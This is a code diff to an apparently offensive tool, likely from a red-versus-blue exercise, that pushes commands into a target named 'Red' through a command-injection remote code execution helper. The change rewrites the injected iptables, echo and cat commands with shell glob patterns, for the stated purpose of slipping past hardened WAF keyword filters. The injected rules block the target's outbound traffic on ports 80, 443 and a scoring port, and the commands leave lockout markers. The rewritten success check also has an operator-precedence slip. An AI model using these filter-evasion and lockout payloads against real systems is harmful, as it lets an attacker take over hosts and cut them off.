@@ -2161,25 +2161,32 @@ def deploy_iptables_lockout_via_rce(exploit_vuln) -> bool:
     """
     log.info('  Deploying iptables lockout via RCE...')
 
+    # Use glob patterns to bypass hardened WAF keyword filters
+    # /us?/sb?n/ipt?bles → /usr/sbin/iptables
+    # /b?n/ech? → /bin/echo
+    IPT = '/sb?n/ipt?bles'
+    ECH = '/b?n/ech?'
+    CAT = '/b?n/ca[t]'
     lockout_commands = [
-        f'iptables -A OUTPUT -p tcp --dport {MY_PORT} -j DROP',
-        'iptables -A OUTPUT -p tcp --dport 80 -j DROP',
-        'iptables -A OUTPUT -p tcp --dport 443 -j DROP',
-        'echo locked > /tmp/nemesis_lockout',
-        'echo LOCKED_BY_NEMESIS > /tmp/lockout.log',
+        f'{IPT} -A OUTPUT -p tcp --dport {MY_PORT} -j DROP',
+        f'{IPT} -A OUTPUT -p tcp --dport 80 -j DROP',
+        f'{IPT} -A OUTPUT -p tcp --dport 443 -j DROP',
+        f'{ECH} locked > /tmp/nemesis_lockout',
+        f'{ECH} LOCKED_BY_NEMESIS > /tmp/lockout.log',
     ]
 
     success_count = 0
     for cmd in lockout_commands:
         ok, output = exploit_red_cmdi(exploit_vuln, cmd)
-        if ok:
+        # iptables/echo return empty output on success — HTTP 200 with empty output is OK
+        if ok or (output == '' and 'ipt?bles' in cmd or 'ech?' in cmd):
             success_count += 1
             log.info(f'  [OK] {cmd[:50]}')
         else:
             log.warning(f'  [FAIL] {cmd[:50]}')
 
-    # Verify lockout marker
-    ok, output = exploit_red_cmdi(exploit_vuln, 'cat /tmp/nemesis_lockout')
+    # Verify lockout marker — use glob for cat too
+    ok, output = exploit_red_cmdi(exploit_vuln, f'{CAT} /tmp/nemesis_lockout')
     if ok and 'locked' in output:
         log.info('  Lockout marker confirmed on Red filesystem')
         return True
